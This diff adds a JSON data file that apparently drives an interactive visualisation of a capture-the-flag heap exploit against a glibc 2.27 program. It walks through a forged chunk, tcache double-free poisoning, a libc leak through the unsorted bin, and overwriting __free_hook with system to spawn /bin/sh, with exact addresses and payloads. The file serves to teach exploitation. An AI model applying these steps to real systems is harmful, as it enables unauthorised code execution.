@@ -1,0 +1,458 @@
+{
+  "chainLabel": "The free list in this step",
+  "legend": [
+    ["write", "just written"],
+    ["read", "read or called"],
+    ["mark", "in a free list"]
+  ],
+  "sections": [
+    {
+      "title": "Name buffer and ptr, fixed addresses (no PIE)",
+      "rows": [
+        {
+          "key": "a60",
+          "label": "0x602060",
+          "value": "0x0",
+          "note": "<b>name</b>, A: prev_size"
+        },
+        {
+          "key": "a68",
+          "label": "0x602068",
+          "value": "0x501",
+          "note": "<b>size 0x500</b>, fake chunk A"
+        },
+        {
+          "key": "a70",
+          "label": "0x602070",
+          "value": "0x0",
+          "note": "A's user pointer"
+        },
+        {
+          "key": "a78",
+          "label": "0x602078",
+          "value": "0x0",
+          "note": ""
+        },
+        {
+          "key": "ptr",
+          "label": "0x602088",
+          "value": "0x0",
+          "note": "<b>ptr</b>: empty"
+        }
+      ]
+    },
+    {
+      "title": "Inside A, used later",
+      "rows": [
+        {
+          "key": "re8",
+          "label": "0x6020e8",
+          "value": "0x0",
+          "note": ""
+        },
+        {
+          "key": "rf0",
+          "label": "0x6020f0",
+          "value": "0x0",
+          "note": ""
+        }
+      ]
+    },
+    {
+      "title": "Fake chunks B and C, at A + 0x500",
+      "rows": [
+        {
+          "key": "b60",
+          "label": "0x602560",
+          "value": "0x0",
+          "note": "B: prev_size"
+        },
+        {
+          "key": "b68",
+          "label": "0x602568",
+          "value": "0x0",
+          "note": "B: size"
+        },
+        {
+          "key": "c88",
+          "label": "0x602588",
+          "value": "0x0",
+          "note": "C: size"
+        }
+      ]
+    },
+    {
+      "title": "Heap",
+      "rows": [
+        {
+          "key": "h",
+          "label": "0x603260",
+          "note": "not allocated yet"
+        }
+      ]
+    },
+    {
+      "title": "libc, offset from its base",
+      "rows": [
+        {
+          "key": "hook",
+          "label": "+0x3ed8e8",
+          "value": "0x0",
+          "note": "<b>__free_hook</b>"
+        }
+      ]
+    },
+    {
+      "title": "Free lists: the first entry",
+      "rows": [
+        {
+          "key": "t60",
+          "label": "[0x60]",
+          "note": "empty"
+        },
+        {
+          "key": "t70",
+          "label": "[0x70]",
+          "note": "empty"
+        },
+        {
+          "key": "t80",
+          "label": "[0x80]",
+          "note": "empty"
+        },
+        {
+          "key": "uns",
+          "label": "unsorted",
+          "note": "empty"
+        }
+      ]
+    }
+  ],
+  "phases": [
+    {
+      "label": "Forge the chunk",
+      "tone": "info",
+      "steps": [
+        {
+          "label": "name",
+          "title": "Name: a chunk header in the name buffer",
+          "code": "Name: p64(0) + p64(0x501)",
+          "values": [
+            ["prev_size", "0"],
+            ["size", "0x500 | PREV_INUSE", true]
+          ],
+          "body": "The name buffer is always at <code>0x602060</code>. The 16 bytes of our name look like the header of a 0x500 chunk. We call it A, and its user pointer is <code>0x602070</code>.",
+          "note": "The global <code>ptr</code> is at <code>0x602088</code>, so it is inside A.",
+          "set": {}
+        },
+        {
+          "label": "malloc",
+          "title": "malloc(0x50): a normal chunk",
+          "code": "ptr = malloc(0x50)        <b>; 0x603260</b>\nread_str(ptr, 0x40)       <b>; \"AAAAAAAA\"</b>",
+          "values": [
+            ["ptr", "0x603260", true],
+            ["chunk size", "0x60"]
+          ],
+          "body": "The first write puts chunks B and C at <code>0x602560</code>. It starts with a normal chunk on the heap.",
+          "tags": {
+            "h": "ptr"
+          },
+          "set": {
+            "ptr": ["0x603260", "<b>ptr</b> → heap"],
+            "h": ["\"AAAAAAAA\"", "data"]
+          }
+        },
+        {
+          "label": "free ×2",
+          "title": "free, free: the chunk points to itself",
+          "code": "free(ptr)                 <b>; next = NULL</b>\nfree(ptr)                 <b>; next = 0x603260</b>",
+          "values": [
+            ["next", "0x603260", true],
+            ["count", "2", true],
+            ["frees used", "2 of 8", true]
+          ],
+          "body": "The program does not clear <code>ptr</code>, so we can free the same chunk again. tcache in glibc 2.27 does not check for this, and <code>next</code> now points to the chunk itself.",
+          "chain": [
+            {
+              "label": "[0x60]",
+              "sub": "count 2"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x603260"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x603260"
+            },
+            {
+              "label": "…",
+              "style": "plain"
+            }
+          ],
+          "tags": {
+            "h": "ptr"
+          },
+          "set": {
+            "h": ["0x603260", "<b>next</b> → itself"],
+            "t60": ["0x603260", "count 2: the same chunk twice"]
+          }
+        },
+        {
+          "label": "poison",
+          "title": "malloc(0x50, p64(0x602560)): overwrite next",
+          "code": "ptr = malloc(0x50)        <b>; 0x603260 again</b>\nread_str(ptr, 0x40)       <b>; p64(0x602560)</b>",
+          "values": [
+            ["next", "0x602560", true],
+            ["count", "2 → 1", true]
+          ],
+          "body": "We have the chunk, and it is still in the bin. So the first 8 bytes of our data are also its <code>next</code> pointer.",
+          "chain": [
+            {
+              "label": "[0x60]",
+              "sub": "count 1"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x603260"
+            },
+            {
+              "label": "B",
+              "sub": "0x602560",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "h": "ptr"
+          },
+          "set": {
+            "h": ["0x602560", "<b>next</b> → 0x602560"],
+            "t60": ["0x603260", "count 1: chunk → <b>0x602560</b>"]
+          }
+        },
+        {
+          "label": "advance",
+          "title": "malloc(0x50): take the chunk out",
+          "code": "ptr = malloc(0x50)        <b>; 0x603260, third time</b>\ntcache [0x60] = next      <b>; 0x602560</b>",
+          "values": [
+            ["head", "0x602560", true],
+            ["count", "1 → 0", true]
+          ],
+          "body": "The chunk leaves the bin, and our address becomes the head. The data of this chunk does not matter.",
+          "chain": [
+            {
+              "label": "[0x60]",
+              "sub": "count 0"
+            },
+            {
+              "label": "B",
+              "sub": "0x602560",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "h": "ptr"
+          },
+          "set": {
+            "h": ["\"deadbeef\"", "data"],
+            "t60": ["0x602560", "count 0: <b>our address</b>"]
+          }
+        },
+        {
+          "label": "B and C",
+          "title": "malloc(0x50, B + C): write to our address",
+          "code": "ptr = malloc(0x50)        <b>; 0x602560</b>\nread_str(ptr, 0x40)       <b>; two headers, size 0x21</b>",
+          "values": [
+            ["ptr", "0x602560", true],
+            ["count", "0 → −1", true]
+          ],
+          "body": "The count is 0, but glibc 2.27 only checks that the head is not <code>NULL</code>. <code>malloc</code> returns our address, and the data becomes the headers of B and C.",
+          "note": "These five steps are one call of <code>write()</code> in the exploit.",
+          "tags": {
+            "b60": "ptr"
+          },
+          "set": {
+            "ptr": ["0x602560", "<b>ptr</b> → B"],
+            "b68": ["0x21", "B: size 0x20, <b>A in use</b>"],
+            "c88": ["0x21", "C: size 0x20, <b>B in use</b>"],
+            "t60": [null, "count −1: empty"]
+          }
+        },
+        {
+          "label": "ptr = A",
+          "title": "write(0x60, 0x602070, \"a\"): point ptr to A",
+          "code": "malloc, free, free, malloc, malloc\nptr = malloc(0x60)        <b>; 0x602070</b>",
+          "values": [
+            ["ptr", "0x602070", true],
+            ["frees used", "4 of 8", true]
+          ],
+          "body": "The same five steps with another size. The data does not matter here. We only need <code>malloc</code> to return A, because the program stores the result in <code>ptr</code>.",
+          "tags": {
+            "a70": "ptr"
+          },
+          "set": {
+            "a70": ["0x61", "data, \"a\""],
+            "ptr": ["0x602070", "<b>ptr</b> → A"],
+            "t70": [null, "count −1: empty"]
+          }
+        }
+      ]
+    },
+    {
+      "label": "Leak libc",
+      "tone": "warning",
+      "steps": [
+        {
+          "label": "free A",
+          "title": "free(A): into the unsorted bin",
+          "code": "free(0x602070)\n  size 0x500 &gt; 0x410      <b>; too large for tcache</b>\n  B.size &amp; 1 = 1          <b>; A is in use</b>\n  C.size &amp; 1 = 1          <b>; B is in use</b>",
+          "values": [
+            ["fd", "0x1555551ebca0", true],
+            ["bk", "0x1555551ebca0", true],
+            ["frees used", "5 of 8", true]
+          ],
+          "body": "The unsorted bin is a circular list, and its head is in <code>main_arena</code> in libc. A is the only chunk, so <code>fd</code> and <code>bk</code> both point to the head.",
+          "note": "<code>free</code> also clears <code>fd_nextsize</code> and <code>bk_nextsize</code> of a large chunk. The second one is at <code>0x602088</code>, so <code>ptr</code> becomes <code>NULL</code>.",
+          "chain": [
+            {
+              "label": "unsorted",
+              "sub": "main_arena + 0x60"
+            },
+            {
+              "label": "A",
+              "sub": "0x602060",
+              "tone": "danger"
+            },
+            {
+              "label": "unsorted",
+              "sub": "main_arena + 0x60"
+            }
+          ],
+          "mark": ["a60", "a68"],
+          "set": {
+            "a70": ["0x1555551ebca0", "<b>fd</b> → unsorted bin"],
+            "a78": ["0x1555551ebca0", "<b>bk</b> → unsorted bin"],
+            "ptr": ["0x0", "<b>ptr</b>: cleared"],
+            "b60": ["0x500", "B: prev_size = 0x500"],
+            "b68": ["0x20", "B: size 0x20, <b>A is free</b>"],
+            "uns": ["0x602060", "fake chunk A"]
+          }
+        },
+        {
+          "label": "Info",
+          "title": "Info: read the name back",
+          "code": "write(1, name, 0x20)\n\nlibc = 0x1555551ebca0 - 0x3ebca0",
+          "values": [
+            ["fd", "0x1555551ebca0"],
+            ["libc base", "0x155554e00000", true],
+            ["system", "0x155554e4f440", true]
+          ],
+          "body": "The program prints 0x20 bytes from <code>0x602060</code>: the header of A, <code>fd</code> and <code>bk</code>. This gives us the libc base.",
+          "read": ["a60", "a68", "a70", "a78"],
+          "set": {}
+        }
+      ]
+    },
+    {
+      "label": "__free_hook",
+      "tone": "success",
+      "steps": [
+        {
+          "label": "poison",
+          "title": "Poison [0x80] with __free_hook",
+          "code": "ptr = malloc(0x70)        <b>; cut from A: 0x602070</b>\nfree(ptr); free(ptr)\nptr = malloc(0x70)        <b>; p64(__free_hook)</b>",
+          "values": [
+            ["next", "__free_hook", true],
+            ["frees used", "7 of 8", true]
+          ],
+          "body": "The same steps again. tcache <code>[0x80]</code> is empty, so <code>malloc</code> cuts the chunk from the front of A. The rest of A goes back to the unsorted bin.",
+          "chain": [
+            {
+              "label": "[0x80]",
+              "sub": "count 1"
+            },
+            {
+              "label": "chunk",
+              "sub": "0x602070"
+            },
+            {
+              "label": "__free_hook",
+              "sub": "0x1555551ed8e8",
+              "tone": "danger"
+            }
+          ],
+          "tags": {
+            "a70": "ptr"
+          },
+          "set": {
+            "a68": ["0x81", "size 0x80, cut from A"],
+            "a70": ["0x1555551ed8e8", "<b>next</b> → __free_hook"],
+            "a78": ["0x1555551ec0d0", "old list pointer"],
+            "ptr": ["0x602070", "<b>ptr</b> → 0x602070"],
+            "re8": ["0x481", "size 0x480, the rest of A"],
+            "rf0": ["0x1555551ebca0", "fd → unsorted bin"],
+            "b60": ["0x480", "B: prev_size = 0x480"],
+            "t80": ["0x602070", "count 1: chunk → <b>__free_hook</b>"],
+            "uns": ["0x6020e0", "the rest of A"]
+          }
+        },
+        {
+          "label": "hook",
+          "title": "__free_hook = system",
+          "code": "malloc(0x70)              <b>; 0x602070 again</b>\nptr = malloc(0x70)        <b>; __free_hook</b>\nread_str(ptr, 0x60)       <b>; p64(system)</b>",
+          "values": [
+            ["__free_hook", "system", true],
+            ["ptr", "__free_hook", true]
+          ],
+          "body": "From now on, <code>free(ptr)</code> calls <code>system(ptr)</code>. However, <code>ptr</code> points to the hook itself, which is not a useful command.",
+          "mark": ["re8", "rf0"],
+          "tags": {
+            "hook": "ptr"
+          },
+          "set": {
+            "a70": ["\"deadbeef\"", "data"],
+            "ptr": ["0x1555551ed8e8", "<b>ptr</b> → __free_hook"],
+            "hook": ["0x155554e4f440", "<b>__free_hook</b> = <b>system</b>"],
+            "t80": [null, "count −1: empty"]
+          }
+        },
+        {
+          "label": "/bin/sh",
+          "title": "malloc(0x80, \"/bin/sh\"): write the command",
+          "code": "ptr = malloc(0x80)        <b>; cut from A: 0x6020f0</b>\nread_str(ptr, 0x70)       <b>; \"/bin/sh\\0\"</b>",
+          "values": [
+            ["ptr", "0x6020f0", true],
+            ["*ptr", "\"/bin/sh\"", true]
+          ],
+          "body": "A normal allocation moves <code>ptr</code> to a chunk with our command.",
+          "tags": {
+            "rf0": "ptr"
+          },
+          "set": {
+            "ptr": ["0x6020f0", "<b>ptr</b> → \"/bin/sh\""],
+            "re8": ["0x91", "size 0x90, cut from A"],
+            "rf0": ["\"/bin/sh\"", "data"],
+            "b60": ["0x3f0", "B: prev_size = 0x3f0"],
+            "uns": ["0x602170", "the rest of A"]
+          }
+        },
+        {
+          "label": "shell",
+          "title": "free(ptr): system(\"/bin/sh\")",
+          "code": "free(0x6020f0)\n  __free_hook(0x6020f0)   <b>; system(\"/bin/sh\")</b>",
+          "values": [
+            ["rip", "system", true],
+            ["rdi", "0x6020f0"],
+            ["frees used", "8 of 8", true]
+          ],
+          "body": "This is the last free that we have. Both functions take their first argument from <code>rdi</code>, so the chunk becomes the command.",
+          "read": ["hook", "rf0"],
+          "tags": {
+            "rf0": "ptr"
+          },
+          "set": {}
+        }
+      ]
+    }
+  ]
+}
